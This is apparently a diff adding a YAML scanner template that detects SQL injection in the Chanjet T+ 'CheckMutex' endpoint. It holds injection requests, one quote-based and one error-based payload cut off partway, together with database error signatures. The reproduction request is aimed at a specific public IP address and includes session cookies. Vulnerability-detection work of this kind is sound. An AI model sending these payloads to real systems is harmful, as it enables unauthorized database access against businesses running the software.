@@ -1,0 +1,97 @@
+Id:
+VulnIde: 'vuln-Tss-0052-2'
+Name: '畅捷通T+注入shell'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/tplus/ajaxpro/Ufida.T.SM.UIP.MultiCompanyController,Ufida.T.SM.UIP.ashxmethod=CheckMutex'
+    PostData: |-
+      ;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      {"accNum": "3'", "functionTag": "SYS0104", "url": ""}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】影响版本
+
+  畅捷通T+ 13.0
+
+  畅捷通T+ 16.0
+
+  复现
+
+
+
+
+
+
+  POST /tplus/ajaxpro/Ufida.T.SM.UIP.MultiCompanyController,Ufida.T.SM.UIP.ashxmethod=CheckMutex HTTP/1.1
+  Host: your-ip
+  Accept: */*
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh
+  ;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+
+  {"accNum": "3'", "functionTag": "SYS0104", "url": ""}
+
+
+
+
+
+
+  POST /tplus/ajaxpro/Ufida.T.SM.UIP.MultiCompanyController,Ufida.T.SM.UIP.ashxmethod=CheckMutex HTTP/1.1
+  Host: 115.213.63.179:1000
+  If-Modified-Since: Fri, 07 Jul 2023 01:50:37 GMT
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.5359.125 Safari/537.36
+  If-None-Match: tplus.js.login50096206DF4E60160380D667BB901939.js.ashx
+  Accept: */*
+  Referer: http://115.213.63.179:1000/tplus/view/login.html
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Cookie: ASP.NET_SessionId=5igl52dcefcqlcsqtr10115l; Hm_lvt_fd4ca40261bc424e2d120b806d985a14=1688694643; Hm_lpvt_fd4ca40261bc424e2d120b806d985a14=1688694643
+  Connection: close
+  Content-Length: 248
+
+  {"accNum": "3' AND 5227 IN (SELECT (CHAR(113)+CHAR(118)
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-1630）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://115.213.63.179:1000/tplus/view/login.html'
+PocType: yaml
+PocNum: 1
+Hash: ""
